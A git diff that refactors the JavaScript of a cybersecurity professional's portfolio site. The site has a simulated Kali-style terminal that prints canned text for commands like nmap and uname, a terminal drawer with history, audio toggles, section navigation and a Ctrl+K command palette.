+        { kind: 'out', text: '22/tcp open ssh-hardening | 80/tcp open appsec-http | 443/tcp open net-sec-tls | 514/udp open soc-syslog | 8080/tcp open dfir-forensics' },
       ];
     }
-    if (lower === 'cat skills.txt' || lower === 'skills') {
-      const lines = [{ kind: 'accent', text: '# === EBENEZER PAUL G // CYBERSECURITY ARSENAL ===' }];
+    if (low === 'cat skills.txt' || low === 'skills') {
+      const out = [{ kind: 'accent', text: '# === EBENEZER PAUL G // CYBERSECURITY ARSENAL ===' }];
       SKILL_GROUPS.forEach((g) => {
-        lines.push({ kind: 'accent', text: `[${g.category}]` });
-        lines.push({ kind: 'out', text: '  ' + g.items.map((i) => i.name).join(' · ') });
+        out.push({ kind: 'accent', text: `[${g.category}]` });
+        out.push({ kind: 'out', text: '  ' + g.items.map((i) => i.name).join(' · ') });
       });
-      return lines;
+      return out;
     }
-    if (lower === 'cat projects.json' || lower === 'labs' || lower === 'projects') {
-      const payload = LAB_PROJECTS.map((p) => ({
-        id: p.id,
-        title: p.title,
-        category: p.category,
-        stack: p.stack,
-      }));
-      return JSON.stringify(payload, null, 2)
-        .split('\n')
-        .map((line) => ({ kind: 'out', text: line }));
+    if (low === 'cat projects.json' || low === 'labs') {
+      return JSON.stringify(
+        LAB_PROJECTS.map((p) => ({ id: p.id, title: p.title, category: p.category, stack: p.stack })),
+        null,
+        2
+      ).split('\n').map((l) => ({ kind: 'out', text: l }));
     }
-    if (lower === 'uname -a') {
-      return [
-        {
-          kind: 'out',
-          text: 'Linux kali-hyprland 6.11.2-kali-amd64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux (Dual-Boot: Windows 11)',
-        },
-      ];
+    if (low === 'uname -a') {
+      return [{ kind: 'out', text: 'Linux kali-hyprland 6.11.2-kali-amd64 #1 SMP PREEMPT_DYNAMIC x86_64 GNU/Linux (Dual-Boot: Windows 11)' }];
     }
-    if (lower === 'phone') {
-      return [{ kind: 'accent', text: `Direct Phone & WhatsApp: ${PROFILE.phone}` }];
+    if (low === 'theme light' || low === 'theme dark') {
+      const t = setTheme(low.endsWith('light') ? 'light' : 'dark');
+      return [{ kind: 'accent', text: `Theme set to ${t}.` }];
     }
-    if (lower === 'email') {
-      return [{ kind: 'accent', text: `Direct Email: ${PROFILE.email}` }];
-    }
-    if (lower === 'theme light' || lower === 'theme dark') {
-      const next = setTheme(lower.endsWith('light') ? 'light' : 'dark');
-      return [{ kind: 'accent', text: `Theme switched to '${next}'.` }];
-    }
-    if (lower === 'jazz on' || lower === 'jazz off') {
-      const wantOn = lower.endsWith('on');
-      if (wantOn && !soundEngine.jazzEnabled) {
-        soundEngine.startJazz();
-        syncAudioUI();
-      } else if (!wantOn && soundEngine.jazzEnabled) {
-        soundEngine.stopJazz();
-        syncAudioUI();
-      }
-      return [{ kind: 'accent', text: `Ambient lo-fi jazz ${wantOn ? 'enabled' : 'muted'}.` }];
-    }
-    return [{ kind: 'error', text: `zsh: command not found: ${rawCmd}. Type 'help' for commands.` }];
+    return [{ kind: 'error', text: `zsh: command not found: ${cmd}. Try 'help'.` }];
   }
 
-  // Bento inline terminal
-  function runBentoCmd(raw) {
+  function runInlineCmd(raw) {
     const cmd = raw.trim();
     if (!cmd || !terminalOutput) return;
-    const lower = cmd.toLowerCase();
-    if (lower === 'clear') {
-      terminalOutput.innerHTML = `<div class="term-line"><span class="term-prompt">ebenezer@kali:~$</span> <span class="text-gold">Console cleared. Type 'help'.</span></div>`;
+    if (cmd.toLowerCase() === 'clear') {
+      terminalOutput.innerHTML = '';
       return;
     }
-    const cmdLine = document.createElement('div');
-    cmdLine.className = 'term-line';
-    cmdLine.innerHTML = `<span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd"></span>`;
-    cmdLine.querySelector('.term-cmd').textContent = cmd;
-    terminalOutput.appendChild(cmdLine);
+    const line = document.createElement('div');
+    line.className = 'term-line';
+    line.innerHTML = `<span class="term-prompt">ebenezer@kali:~$</span> <span class="term-cmd"></span>`;
+    line.querySelector('.term-cmd').textContent = cmd;
+    terminalOutput.appendChild(line);
 
-    const outWrap = document.createElement('div');
-    outWrap.className = 'term-response';
-    getCommandLines(cmd).forEach((entry) => {
-      const pre = document.createElement('div');
-      if (entry.kind === 'accent') pre.className = 'text-gold';
-      if (entry.kind === 'error') pre.style.color = '#f87171';
-      pre.textContent = entry.text;
-      outWrap.appendChild(pre);
+    const resp = document.createElement('div');
+    resp.className = 'term-response';
+    getShellOutput(cmd).forEach((e) => {
+      const d = document.createElement('div');
+      if (e.kind === 'accent') d.className = 'text-gold';
+      if (e.kind === 'error') d.style.color = '#f87171';
+      d.textContent = e.text;
+      resp.appendChild(d);
     });
-    terminalOutput.appendChild(outWrap);
+    terminalOutput.appendChild(resp);
     terminalOutput.scrollTop = terminalOutput.scrollHeight;
   }
 
   terminalInput?.addEventListener('keydown', (e) => {
     soundEngine.playKeystroke();
     if (e.key === 'Enter') {
-      runBentoCmd(terminalInput.value);
+      runInlineCmd(terminalInput.value);
       terminalInput.value = '';
     }
   });
   terminalSubmitBtn?.addEventListener('click', () => {
     if (terminalInput) {
-      runBentoCmd(terminalInput.value);
+      runInlineCmd(terminalInput.value);
       terminalInput.value = '';
     }
   });
 
-  // Slide-Up Persistent Terminal Drawer
+  // Slide-Up Terminal Drawer
   const terminalDrawer = document.getElementById('terminalDrawer');
   const drawerToggleBtn = document.getElementById('drawerToggleBtn');
   const drawerCloseBtn = document.getElementById('drawerCloseBtn');
   const openDrawerHeroBtn = document.getElementById('openDrawerHeroBtn');
   const drawerTerminalBody = document.getElementById('drawerTerminalBody');
   const drawerTerminalInput = document.getElementById('drawerTerminalInput');
-  const drawerHistory = [];
-  let drawerHistIdx = -1;
-  const AUTOCOMPLETE_CMDS = [
-    'help',
-    'whoami',
-    'nmap',
-    'cat skills.txt',
-    'cat projects.json',
-    'uname -a',
-    'phone',
-    'email',
-    'theme light',
-    'theme dark',
-    'jazz on',
-    'jazz off',
-    'clear',
-    'exit',
-  ];
+  const hist = [];
+  let hIdx = -1;
 
   function setDrawerOpen(open) {
     if (!terminalDrawer || !drawerToggleBtn) return;
-    soundEngine.playDrawerToggle(open);
+    soundEngine.playClick();
     if (open) {
       terminalDrawer.removeAttribute('hidden');
       drawerToggleBtn.classList.add('is-active');
-      window.setTimeout(() => drawerTerminalInput?.focus(), 60);
+      window.setTimeout(() => drawerTerminalInput?.focus(), 50);
     } else {
       terminalDrawer.setAttribute('hidden', '');
       drawerToggleBtn.classList.remove('is-active');
@@ -1638,44 +1521,35 @@ document.addEventListener('DOMContentLoaded', () => {
   function runDrawerCmd(raw) {
     const cmd = raw.trim();
     if (!cmd || !drawerTerminalBody) return;
-    drawerHistory.unshift(cmd);
-    drawerHistIdx = -1;
-
-    const lower = cmd.toLowerCase();
-    if (lower === 'clear') {
+    hist.unshift(cmd);
+    hIdx = -1;
+    if (cmd.toLowerCase() === 'clear') {
       drawerTerminalBody.innerHTML = '';
       return;
     }
-    if (lower === 'exit') {
+    if (cmd.toLowerCase() === 'exit') {
       setDrawerOpen(false);
       return;
     }
-
-    const cmdPre = document.createElement('pre');
-    cmdPre.className = 'term-line is-cmd';
-    cmdPre.textContent = `ebenezer@kali:~$ ${cmd}`;
-    drawerTerminalBody.appendChild(cmdPre);
-
-    getCommandLines(cmd).forEach((entry) => {
-      const pre = document.createElement('pre');
-      pre.className = `term-line is-${entry.kind}`;
-      pre.textContent = entry.text;
-      drawerTerminalBody.appendChild(pre);
+    const p = document.createElement('pre');
+    p.className = 'term-line is-cmd';
+    p.textContent = `ebenezer@kali:~$ ${cmd}`;
+    drawerTerminalBody.appendChild(p);
+    getShellOutput(cmd).forEach((e) => {
+      const o = document.createElement('pre');
+      o.className = `term-line is-${e.kind}`;
+      o.textContent = e.text;
+      drawerTerminalBody.appendChild(o);
     });
     drawerTerminalBody.scrollTop = drawerTerminalBody.scrollHeight;
   }
 
-  drawerToggleBtn?.addEventListener('click', () => {
-    const isHidden = terminalDrawer?.hasAttribute('hidden');
-    setDrawerOpen(Boolean(isHidden));
-  });
+  drawerToggleBtn?.addEventListener('click', () => setDrawerOpen(Boolean(terminalDrawer?.hasAttribute('hidden'))));
   drawerCloseBtn?.addEventListener('click', () => setDrawerOpen(false));
   openDrawerHeroBtn?.addEventListener('click', () => setDrawerOpen(true));
-
-  document.querySelectorAll('[data-drawer-cmd]').forEach((chip) => {
-    chip.addEventListener('click', () => {
-      soundEngine.playClick();
-      const cmd = chip.getAttribute('data-drawer-cmd');
+  document.querySelectorAll('[data-drawer-cmd]').forEach((c) => {
+    c.addEventListener('click', () => {
+      const cmd = c.getAttribute('data-drawer-cmd');
       if (cmd) runDrawerCmd(cmd);
     });
   });
@@ -1685,251 +1559,203 @@ document.addEventListener('DOMContentLoaded', () => {
     if (e.key === 'Enter') {
       runDrawerCmd(drawerTerminalInput.value);
       drawerTerminalInput.value = '';
-    } else if (e.key === 'ArrowUp') {
+    } else if (e.key === 'ArrowUp' && hist.length) {
       e.preventDefault();
-      if (drawerHistory.length > 0) {
-        drawerHistIdx = Math.min(drawerHistIdx + 1, drawerHistory.length - 1);
-        drawerTerminalInput.value = drawerHistory[drawerHistIdx];
-      }
+      hIdx = Math.min(hIdx + 1, hist.length - 1);
+      drawerTerminalInput.value = hist[hIdx];
     } else if (e.key === 'ArrowDown') {
       e.preventDefault();
-      if (drawerHistIdx > 0) {
-        drawerHistIdx--;
-        drawerTerminalInput.value = drawerHistory[drawerHistIdx];
+      if (hIdx > 0) {
+        hIdx--;
+        drawerTerminalInput.value = hist[hIdx];
       } else {
-        drawerHistIdx = -1;
+        hIdx = -1;
         drawerTerminalInput.value = '';
       }
-    } else if (e.key === 'Tab') {
-      e.preventDefault();
-      const val = drawerTerminalInput.value.toLowerCase();
-      const match = AUTOCOMPLETE_CMDS.find((c) => c.startsWith(val));
-      if (match) drawerTerminalInput.value = match;
     }
   });
 
   // =========================================================================
-  // 15. Audio Controls (Lo-Fi Jazz & SFX) + Copy Contact Actions
+  // 13. Navigation, Audio Controls, Copy & Command Palette
   // =========================================================================
+  const chapterIds = ['hero', 'ops', 'domains', 'labs', 'arsenal', 'contact'];
+  function jumpToChapter(id) {
+    soundEngine.playClick();
+    document.getElementById(id)?.scrollIntoView({ behavior: 'smooth' });
+  }
+
+  document.querySelectorAll('[data-chapter-jump], .site-nav__link').forEach((el) => {
+    el.addEventListener('click', (e) => {
+      const id = el.getAttribute('data-chapter-jump') || el.getAttribute('data-chapter');
+      if (id) {
+        e.preventDefault();
+        jumpToChapter(id);
+      }
+    });
+  });
+
+  document.querySelectorAll('.rail-pip').forEach((pip) => {
+    pip.addEventListener('click', () => {
+      const id = pip.getAttribute('data-rail-target');
+      if (id) jumpToChapter(id);
+    });
+  });
+
+  window.addEventListener('scroll', () => {
+    const probe = window.scrollY + window.innerHeight * 0.35;
+    let curId = 'hero';
+    for (let i = chapterIds.length - 1; i >= 0; i--) {
+      const el = document.getElementById(chapterIds[i]);
+      if (el && el.offsetTop <= probe) {
+        curId = chapterIds[i];
+        break;
+      }
+    }
+    document.querySelectorAll('.site-nav__link').forEach((a) => {
+      a.classList.toggle('active', a.getAttribute('data-chapter') === curId);
+    });
+    document.querySelectorAll('.rail-pip').forEach((p) => {
+      p.classList.toggle('is-active', p.getAttribute('data-rail-target') === curId);
+    });
+  }, { passive: true });
+
+  const menuToggle = document.getElementById('menuToggle');
+  const navLinks = document.getElementById('navLinks');
+  menuToggle?.addEventListener('click', () => {
+    const open = navLinks?.classList.toggle('open');
+    menuToggle.setAttribute('aria-expanded', String(Boolean(open)));
+  });
+  navLinks?.querySelectorAll('a').forEach((a) => {
+    a.addEventListener('click', () => navLinks.classList.remove('open'));
+  });
+
+  // Audio buttons
   const jazzToggleBtn = document.getElementById('jazzToggleBtn');
   const jazzToggleLabel = document.getElementById('jazzToggleLabel');
   const jazzWaveform = document.getElementById('jazzWaveform');
   const sfxToggleBtn = document.getElementById('sfxToggleBtn');
   const sfxToggleLabel = document.getElementById('sfxToggleLabel');
 
-  function syncAudioUI() {
-    if (jazzToggleBtn && jazzToggleLabel && jazzWaveform) {
-      jazzToggleBtn.classList.toggle('is-active', soundEngine.jazzEnabled);
-      jazzToggleLabel.textContent = soundEngine.jazzEnabled ? 'Lo-Fi Jazz: ON' : 'Lo-Fi Jazz';
-      if (soundEngine.jazzEnabled) {
-        jazzWaveform.removeAttribute('hidden');
-      } else {
-        jazzWaveform.setAttribute('hidden', '');
-      }
+  function syncAudio() {
+    jazzToggleBtn?.classList.toggle('is-active', soundEngine.jazzEnabled);
+    if (jazzToggleLabel) jazzToggleLabel.textContent = soundEngine.jazzEnabled ? 'AMBIENT: ON' : 'AMBIENT';
+    if (jazzWaveform) {
+      if (soundEngine.jazzEnabled) jazzWaveform.removeAttribute('hidden');
+      else jazzWaveform.setAttribute('hidden', '');
     }
-    if (sfxToggleBtn && sfxToggleLabel) {
-      sfxToggleBtn.classList.toggle('is-active', soundEngine.sfxEnabled);
-      sfxToggleLabel.textContent = `SFX: ${soundEngine.sfxEnabled ? 'ON' : 'OFF'}`;
-    }
+    sfxToggleBtn?.classList.toggle('is-active', soundEngine.sfxEnabled);
+    if (sfxToggleLabel) sfxToggleLabel.textContent = `SFX: ${soundEngine.sfxEnabled ? 'ON' : 'OFF'}`;
   }
-  syncAudioUI();
+  syncAudio();
 
   jazzToggleBtn?.addEventListener('click', () => {
-    soundEngine.playClick();
-    if (soundEngine.jazzEnabled) {
-      soundEngine.stopJazz();
-    } else {
-      soundEngine.startJazz();
-    }
-    syncAudioUI();
+    if (soundEngine.jazzEnabled) soundEngine.stopJazz();
+    else soundEngine.startJazz();
+    syncAudio();
   });
-
   sfxToggleBtn?.addEventListener('click', () => {
     soundEngine.sfxEnabled = !soundEngine.sfxEnabled;
     if (soundEngine.sfxEnabled) soundEngine.playClick();
-    syncAudioUI();
+    syncAudio();
   });
 
-  document.getElementById('copyEmailHeroBtn')?.addEventListener('click', (e) => {
-    copyText(PROFILE.email, e.currentTarget);
-  });
-  document.getElementById('copyEmailMainBtn')?.addEventListener('click', (e) => {
-    copyText(PROFILE.email, e.currentTarget);
-  });
-  document.getElementById('copyPhoneMainBtn')?.addEventListener('click', (e) => {
-    copyText(PROFILE.phone, e.currentTarget);
-  });
+  document.getElementById('copyEmailHeroBtn')?.addEventListener('click', (e) => copyText(PROFILE.email, e.currentTarget));
+  document.getElementById('copyEmailMainBtn')?.addEventListener('click', (e) => copyText(PROFILE.email, e.currentTarget));
+  document.getElementById('copyPhoneMainBtn')?.addEventListener('click', (e) => copyText(PROFILE.phone, e.currentTarget));
 
-  // =========================================================================
-  // 16. Command Palette (Cmd/Ctrl + K) & Global Keyboard Shortcuts
-  // =========================================================================
+  // Command Palette
   const cmdBackdrop = document.getElementById('cmdPaletteBackdrop');
-  const cmdPaletteBtn = document.getElementById('cmdPaletteBtn');
-  const cmdCloseBtn = document.getElementById('cmdCloseBtn');
   const cmdSearchInput = document.getElementById('cmdSearchInput');
   const cmdResults = document.getElementById('cmdResults');
-
-  const COMMAND_ITEMS = [
-    { label: '01 · Jump to Overview', tag: 'SECTION', action: () => jumpToChapter('hero') },
-    { label: '02 · Jump to Command Desk & Telemetry', tag: 'SECTION', action: () => jumpToChapter('telemetry') },
-    { label: '03 · Jump to Five Security Domains', tag: 'SECTION', action: () => jumpToChapter('domains') },
-    { label: '04 · Jump to Engineered Security Labs', tag: 'SECTION', action: () => jumpToChapter('labs') },
-    { label: '05 · Jump to Defense Arsenal & Core Dumps', tag: 'SECTION', action: () => jumpToChapter('arsenal') },
-    { label: '06 · Jump to Connect & Direct Uplink', tag: 'SECTION', action: () => jumpToChapter('contact') },
-    ...LAB_PROJECTS.map((lab) => ({
-      label: `Inspect Lab: ${lab.title}`,
-      tag: 'CASE STUDY',
-      action: () => openLabModal(lab.id),
-    })),
-    ...CORE_DUMP_ENTRIES.map((dump) => ({
-      label: `Read Field Note: ${dump.title}`,
-      tag: 'CORE DUMP',
-      action: () => openDumpModal(dump.id),
-    })),
-    {
-      label: 'Toggle Interactive Kali Terminal Drawer',
-      tag: 'SHELL',
-      action: () => setDrawerOpen(Boolean(terminalDrawer?.hasAttribute('hidden'))),
-    },
-    {
-      label: 'Switch Theme (Obsidian Dark / Swiss-Grid Light)',
-      tag: 'THEME',
-      action: () => {
-        const cur = document.documentElement.getAttribute('data-theme') || 'dark';
-        setTheme(cur === 'dark' ? 'light' : 'dark');
-      },
-    },
-    { label: `Copy Email (${PROFILE.email})`, tag: 'ACTION', action: () => copyText(PROFILE.email) },
-    { label: `Copy Phone (${PROFILE.phone})`, tag: 'ACTION', action: () => copyText(PROFILE.phone) },
-    {
-      label: 'Open GitHub (@ebenezerpaul10)',
-      tag: 'EXTERNAL',
-      action: () => window.open(PROFILE.github, '_blank', 'noopener,noreferrer'),
-    },
-    {
-      label: 'Open LinkedIn (ebenezer-paul-dev)',
-      tag: 'EXTERNAL',
-      action: () => window.open(PROFILE.linkedin, '_blank', 'noopener,noreferrer'),
-    },
+  const CMD_ITEMS = [
+    { label: '01 · Overview & 3D Portrait', tag: 'ACT', action: () => jumpToChapter('hero') },
+    { label: '02 · Daily Ops & SOC Stream', tag: 'ACT', action: () => jumpToChapter('ops') },
+    { label: '03 · Five Security Domains', tag: 'ACT', action: () => jumpToChapter('domains') },
+    { label: '04 · Engineered Security Labs', tag: 'ACT', action: () => jumpToChapter('labs') },
+    { label: '05 · 27-Tool Arsenal & Core Dumps', tag: 'ACT', action: () => jumpToChapter('arsenal') },
+    { label: '06 · Direct Uplink', tag: 'ACT', action: () => jumpToChapter('contact') },
+    ...LAB_PROJECTS.map((l) => ({ label: `Open Dossier: ${l.title}`, tag: 'LAB', action: () => openLabDossier(l.id) })),
+    ...CORE_DUMP_ENTRIES.map((d) => ({ label: `Read Field Note: ${d.title}`, tag: 'NOTE', action: () => openDumpDossier(d.id) })),
+    { label: 'Portrait Mode: Volumetric 3D', tag: 'SHADER', action: () => document.querySelector('[data-portrait-mode="volumetric"]')?.click() },
+    { label: 'Portrait Mode: Bayer Dither', tag: 'SHADER', action: () => document.querySelector('[data-portrait-mode="dither"]')?.click() },
+    { label: 'Portrait Mode: Point Matrix', tag: 'SHADER', action: () => document.querySelector('[data-portrait-mode="points"]')?.click() },
+    { label: 'Toggle Kali Terminal Shell', tag: 'SHELL', action: () => setDrawerOpen(Boolean(terminalDrawer?.hasAttribute('hidden'))) },
+    { label: 'Copy Email', tag: 'COPY', action: () => copyText(PROFILE.email) },
   ];
 
-  let cmdFiltered = COMMAND_ITEMS;
-  let cmdActiveIdx = 0;
-
-  function renderCmdResults(query) {
+  let cmdFiltered = CMD_ITEMS;
+  let cmdIdx = 0;
+  function renderCmd(q) {
     if (!cmdResults) return;
-    const q = query.trim().toLowerCase();
-    cmdFiltered = q
-      ? COMMAND_ITEMS.filter(
-          (item) => item.label.toLowerCase().includes(q) || item.tag.toLowerCase().includes(q)
-        )
-      : COMMAND_ITEMS;
-    cmdActiveIdx = 0;
+    const low = q.trim().toLowerCase();
+    cmdFiltered = low ? CMD_ITEMS.filter((i) => i.label.toLowerCase().includes(low) || i.tag.toLowerCase().includes(low)) : CMD_ITEMS;
+    cmdIdx = 0;
     cmdResults.innerHTML = '';
-
-    if (cmdFiltered.length === 0) {
-      const empty = document.createElement('div');
-      empty.className = 'cmd-item';
-      empty.textContent = 'No matching commands or labs.';
-      cmdResults.appendChild(empty);
-      return;
-    }
-
-    cmdFiltered.forEach((item, idx) => {
-      const btn = document.createElement('button');
-      btn.type = 'button';
-      btn.className = `cmd-item hoverable ${idx === cmdActiveIdx ? 'is-active' : ''}`;
-      btn.innerHTML = `<span></span><span class="cmd-item-tag"></span>`;
-      btn.children[0].textContent = item.label;
-      btn.children[1].textContent = item.tag;
-      btn.addEventListener('click', () => {
-        closeCmdPalette();
-        item.action();
+    cmdFiltered.forEach((it, idx) => {
+      const b = document.createElement('button');
+      b.type = 'button';
+      b.className = `cmd-item hoverable ${idx === 0 ? 'is-active' : ''}`;
+      b.innerHTML = `<span></span><span class="cmd-item-tag"></span>`;
+      b.children[0].textContent = it.label;
+      b.children[1].textContent = it.tag;
+      b.addEventListener('click', () => {
+        cmdBackdrop?.setAttribute('hidden', '');
+        it.action();
       });
-      cmdResults.appendChild(btn);
+      cmdResults.appendChild(b);
     });
   }
 
-  function openCmdPalette() {
+  const openCmd = () => {
     if (!cmdBackdrop || !cmdSearchInput) return;
     soundEngine.playClick();
     cmdBackdrop.removeAttribute('hidden');
     cmdSearchInput.value = '';
-    renderCmdResults('');
+    renderCmd('');
     window.setTimeout(() => cmdSearchInput.focus(), 40);
-  }
-
-  function closeCmdPalette() {
-    cmdBackdrop?.setAttribute('hidden', '');
-  }
-
-  cmdPaletteBtn?.addEventListener('click', openCmdPalette);
-  cmdCloseBtn?.addEventListener('click', closeCmdPalette);
+  };
+  document.getElementById('cmdPaletteBtn')?.addEventListener('click', openCmd);
+  document.getElementById('cmdCloseBtn')?.addEventListener('click', () => cmdBackdrop?.setAttribute('hidden', ''));
   cmdBackdrop?.addEventListener('click', (e) => {
-    if (e.target === cmdBackdrop) closeCmdPalette();
+    if (e.target === cmdBackdrop) cmdBackdrop.setAttribute('hidden', '');
   });
-
-  cmdSearchInput?.addEventListener('input', () => renderCmdResults(cmdSearchInput.value));
+  cmdSearchInput?.addEventListener('input', () => renderCmd(cmdSearchInput.value));
   cmdSearchInput?.addEventListener('keydown', (e) => {
-    if (e.key === 'ArrowDown') {
+    if (e.key === 'ArrowDown' && cmdFiltered.length) {
       e.preventDefault();
-      if (cmdFiltered.length > 0) {
-        cmdActiveIdx = (cmdActiveIdx + 1) % cmdFiltered.length;
-        cmdResults?.querySelectorAll('.cmd-item').forEach((el, i) => {
-          el.classList.toggle('is-active', i === cmdActiveIdx);
-        });
-      }
-    } else if (e.key === 'ArrowUp') {
+      cmdIdx = (cmdIdx + 1) % cmdFiltered.length;
+      cmdResults?.querySelectorAll('.cmd-item').forEach((el, i) => el.classList.toggle('is-active', i === cmdIdx));
+    } else if (e.key === 'ArrowUp' && cmdFiltered.length) {
       e.preventDefault();
-      if (cmdFiltered.length > 0) {
-        cmdActiveIdx = (cmdActiveIdx - 1 + cmdFiltered.length) % cmdFiltered.length;
-        cmdResults?.querySelectorAll('.cmd-item').forEach((el, i) => {
-          el.classList.toggle('is-active', i === cmdActiveIdx);
-        });
-      }
-    } else if (e.key === 'Enter') {
+      cmdIdx = (cmdIdx - 1 + cmdFiltered.length) % cmdFiltered.length;
+      cmdResults?.querySelectorAll('.cmd-item').forEach((el, i) => el.classList.toggle('is-active', i === cmdIdx));
+    } else if (e.key === 'Enter' && cmdFiltered[cmdIdx]) {
       e.preventDefault();
-      const chosen = cmdFiltered[cmdActiveIdx];
-      if (chosen) {
-        closeCmdPalette();
-        chosen.action();
-      }
+      cmdBackdrop?.setAttribute('hidden', '');
+      cmdFiltered[cmdIdx].action();
     }
   });
 
   window.addEventListener('keydown', (e) => {
     if ((e.metaKey || e.ctrlKey) && e.key.toLowerCase() === 'k') {
       e.preventDefault();
-      if (cmdBackdrop?.hasAttribute('hidden')) {
-        openCmdPalette();
-      } else {
-        closeCmdPalette();
-      }
+      if (cmdBackdrop?.hasAttribute('hidden')) openCmd();
+      else cmdBackdrop?.setAttribute('hidden', '');
       return;
     }
-
     if (e.key === 'Escape') {
-      closeCmdPalette();
-      closeDetailModal();
-      scrollHelpPopover?.setAttribute('hidden', '');
+      cmdBackdrop?.setAttribute('hidden', '');
+      closeDossier();
       return;
     }
-
-    const target = e.target;
-    if (target instanceof HTMLElement && ['INPUT', 'TEXTAREA', 'SELECT'].includes(target.tagName)) {
-      return;
-    }
-    if (e.metaKey || e.ctrlKey || e.altKey) return;
-
+    const t = e.target;
+    if (t instanceof HTMLElement && ['INPUT', 'TEXTAREA'].includes(t.tagName)) return;
     if (e.key === '`') {
       e.preventDefault();
       setDrawerOpen(Boolean(terminalDrawer?.hasAttribute('hidden')));
-    } else if (e.key >= '1' && e.key <= '6') {
+    } else if (e.key >= '1' && e.key <= '6' && !e.metaKey && !e.ctrlKey) {
       e.preventDefault();
       jumpToChapter(chapterIds[Number(e.key) - 1]);
-    } else if (e.key === '?') {
-      e.preventDefault();
-      scrollHelpBtn?.click();
     }
   });
 });
